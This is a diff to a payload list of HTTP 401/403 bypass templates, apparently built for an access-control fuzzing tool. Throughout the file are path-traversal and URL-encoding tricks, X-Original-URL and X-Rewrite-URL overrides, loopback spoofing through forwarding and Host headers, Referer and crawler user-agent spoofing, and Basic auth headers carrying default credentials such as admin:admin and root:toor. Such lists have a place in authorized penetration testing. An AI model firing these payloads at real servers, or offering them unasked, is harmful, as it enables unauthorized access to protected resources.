@@ -4,12 +4,9 @@
 # Techniques collected from HackTricks 401/403 bypasses, byp4xx and PayloadsAllTheThings.
 # Warning: POST, PUT, PATCH, DELETE and WebDAV methods can change server state.
 
-# --- Baseline ---
-{base}/{path}
+# --- Slashes and dot segments ---
 {base}/{path}/
 {base}//{path}//
-
-# --- Dot segments and duplicate slashes ---
 {base}/./{path}
 {base}/./{path}/
 {base}/./{path}/./
@@ -17,11 +14,18 @@
 {base}///{path}///
 {base}/{path}/.
 {base}/{path}/./
-{base}/{path}/..
-{base}/{path}/../
-{base}/{path}/../../
-{base}/{path}/../../../
 {base}/{path}//.
+{base}/anything/../{path}
+{base}/anything/..;/{path}
+{base}/anything/%2e%2e/{path}
+{base}/anything/%2e%2e%2f{path}
+{base}/anything/..%2f{path}
+
+# --- Case and character encoding ---
+{base}/{Path}
+{base}/{PATH}
+{base}/{path_hex}
+{base}/{path_hex2}
 
 # --- Encoded dots and slashes ---
 {base}/%2e/{path}
@@ -106,6 +110,8 @@
 # --- URL and path override headers ---
 {base} -H "X-Original-URL: /{path}"
 {base} -H "X-Rewrite-URL: /{path}"
+{base}/anything -H "X-Original-URL: /{path}"
+{base}/anything -H "X-Rewrite-URL: /{path}"
 {base}/{path} -H "X-Original-URL: /{path}"
 {base}/{path} -H "X-Rewrite-URL: /{path}"
 {base}/{path} -H "X-Original-URL: {base}/{path}"
@@ -141,10 +147,24 @@
 {base}/{path} -H "CF-Connecting-IP: 127.0.0.1"
 {base}/{path} -H "X-Custom-IP-Authorization: 127.0.0.1"
 {base}/{path} -H "Forwarded: for=127.0.0.1"
+{base}/{path} -H "X-Forwarded-For: ::1"
+{base}/{path} -H "X-Real-IP: ::1"
+{base}/{path} -H "X-Client-IP: ::1"
+{base}/{path} -H 'Forwarded: for="[::1]"'
+{base}/{path} -H "X-Forwarded-Proto: http"
+{base}/{path} -H "X-Forwarded-Proto: https"
+{base}/{path} -H "X-Forwarded-Scheme: http"
+{base}/{path} -H "X-Forwarded-Scheme: https"
+{base}/{path} -H "X-Forwarded-Port: 80"
+{base}/{path} -H "X-Forwarded-Port: 443"
+{base}/{path} -H "X-Forwarded-Port: 4443"
+{base}/{path} -H "X-Forwarded-Port: 8080"
+{base}/{path} -H "X-Forwarded-Port: 8443"
 
 # --- Host header manipulation ---
 {base}/{path} -H "Host: localhost"
 {base}/{path} -H "Host: 127.0.0.1"
+{base}/{path} -H "Host: [::1]"
 {base}/{path} -H "Host: localhost:80"
 {base}/{path} -H "Host: 127.0.0.1:80"
 {base}/{path} -H "Host: localhost" -H "X-Forwarded-For: 127.0.0.1"
@@ -183,17 +203,19 @@
 {base}/{path}?_method=GET | POST
 {base}/{path}?_method=PUT | POST
 
-# --- POST content types and size ---
-{base}/{path} -H "Content-Length: 0" | POST
+# --- POST content types ---
 {base}/{path} -H "Content-Type: application/json" | POST
 {base}/{path} -H "Content-Type: application/x-www-form-urlencoded" | POST
 {base}/{path} -H "Content-Type: text/plain" | POST
 {base}/{path} -H "Content-Type: application/json" -H "X-Requested-With: XMLHttpRequest" | POST
 
-# --- Auth, user agents and misc headers ---
+# --- Auth, referer, user agents and misc headers ---
 {base}/{path} -H "Authorization: Basic YWRtaW46YWRtaW4="
 {base}/{path} -H "Authorization: Basic YWRtaW46cGFzc3dvcmQ="
 {base}/{path} -H "Authorization: Basic cm9vdDp0b29y"
+{base}/{path} -H "Referer: {base}/{path}"
+{base}/{path} -H "Referer: {base}/"
+{base}/{path} -H "Referer: http://127.0.0.1/{path}"
 {base}/{path} -H "X-Requested-With: XMLHttpRequest"
 {base}/{path} -H "User-Agent: Googlebot/2.1 (+http://www.google.com/bot.html)"
 {base}/{path} -H "User-Agent: Mozilla/5.0 (compatible; bingbot/2.0; +http://www.bing.com/bingbot.htm)"
